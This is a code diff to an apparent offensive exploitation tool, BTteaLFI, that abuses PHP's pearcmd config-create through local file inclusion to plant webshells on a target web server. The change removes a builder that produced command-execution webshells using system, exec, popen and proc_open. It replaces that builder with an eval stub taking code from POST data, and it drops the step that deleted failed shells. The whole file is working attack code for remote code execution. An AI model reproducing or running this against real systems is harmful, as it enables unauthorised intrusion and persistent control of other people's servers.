@@ -1,5 +1,5 @@
 # BTteaLFI
-# Copyright (C) 2024-2025 BTtea
+# Copyright (C) 2024-2027 BTtea
 #
 # This file is licensed under GPLv2. See LICENSE.txt for details.
 
@@ -32,79 +32,48 @@ class PearcmdHandler(BaseRceHandler):
             path = path[:-len(ext)]
         return path
 
-    @staticmethod
-    def _pearcmd_webshell(prefix_marker, suffix_marker,
-                          func_name):
-        """Build a pearcmd-compatible webshell using <?= short tags."""
-        cmd_expr = "$_SERVER['HTTP_X_C']"
-        if func_name in ('passthru', 'system'):
-            exec_tag = f'<?={func_name}({cmd_expr})?>'
-        elif func_name == 'shell_exec':
-            exec_tag = f'<?=shell_exec({cmd_expr})?>'
-        elif func_name == 'exec':
-            exec_tag = (
-                f'<?php exec({cmd_expr},$o);'
-                f'echo implode(chr(10),$o);?>')
-        elif func_name == 'popen':
-            exec_tag = (
-                f'<?=stream_get_contents('
-                f'popen({cmd_expr},"r"))?>')
-        elif func_name == 'proc_open':
-            exec_tag = (
-                f'<?php $p=proc_open({cmd_expr},'
-                f'array(1=>array("pipe","w"),'
-                f'2=>array("pipe","w")),$ps);'
-                f'echo stream_get_contents($ps[1]);'
-                f'proc_close($p);?>')
-        else:
-            exec_tag = f'<?={func_name}({cmd_expr})?>'
-        return (f'<?="{prefix_marker}"?>'
-                f'{exec_tag}'
-                f'<?="{suffix_marker}"?>')
-
     def setup(self):
         if not self._pearcmd_path:
             self.logger.debug(
                 "pearcmd: no pearcmd_path in finding metadata")
             return False
 
-        for func_name in self._get_available_exec_funcs():
-            shell_name = f'bttea_os_{random_string()}.php'
-            self._shell_path = f'{self._shell_dir}/{shell_name}'
-            self._shell_include_path = self._lfi_path(
-                self._shell_path)
+        shell_name = f'bttea_os_{random_string()}.php'
+        self._shell_path = f'{self._shell_dir}/{shell_name}'
+        self._shell_include_path = self._lfi_path(
+            self._shell_path)
 
-            php_code = self._pearcmd_webshell(
-                self.prefix_marker, self.suffix_marker,
-                func_name)
+        url_stub = f'<?=eval($_POST[{self._eval_key}]);?>'
+        argv_part = (f'+config-create+/{url_stub}'
+                     f'+{self._shell_path}')
 
-            argv_part = (f'+config-create+/{php_code}'
-                         f'+{self._shell_path}')
+        self.logger.debug(
+            f"writing eval stub to {self._shell_path}")
 
+        resp = self._send_pearcmd(argv_part)
+        if resp == 'Q':
+            return False
+        if resp is None:
             self.logger.debug(
-                f"writing os-shell webshell to "
-                f"{self._shell_path} ({func_name})")
+                "pearcmd config-create returned no response")
+            self._shell_path = None
+            self._shell_include_path = None
+            return False
 
-            resp = self._send_pearcmd(argv_part)
-            if resp == 'Q':
-                return False
-            if resp is None:
-                self.logger.debug(
-                    "pearcmd config-create returned no response")
-                continue
-
+        for func_name in self._get_available_exec_funcs():
             test_marker = random_string()
-            output = self.execute(f'echo {test_marker}')
+            output = self._send_eval_lfi(
+                self._shell_include_path,
+                f'echo {test_marker}',
+                func_name=func_name)
             if output and test_marker in output:
                 self._exec_func = func_name
                 self.logger.info(
                     f'pearcmd os-shell using {func_name}()',
                     bold=True)
                 return True
-
             self.logger.debug(
-                f'{func_name}: webshell test failed')
-            self.execute(f'rm -f {self._shell_path}')
+                f'{func_name}: test failed')
 
         self._shell_path = None
         self._shell_include_path = None
@@ -119,16 +88,8 @@ class PearcmdHandler(BaseRceHandler):
     def execute(self, cmd):
         if not self._shell_include_path:
             return None
-
-        resp = self._send_lfi(
-            self._shell_include_path,
-            extra_headers={'X-C': cmd})
-
-        if resp == 'Q':
-            return 'Q'
-        if resp is None:
-            return None
-        return self._extract_output(resp.body)
+        return self._send_eval_lfi(
+            self._shell_include_path, cmd)
 
     def _send_pearcmd(self, argv_part):
         """Send a pearcmd request with argv appended to query."""
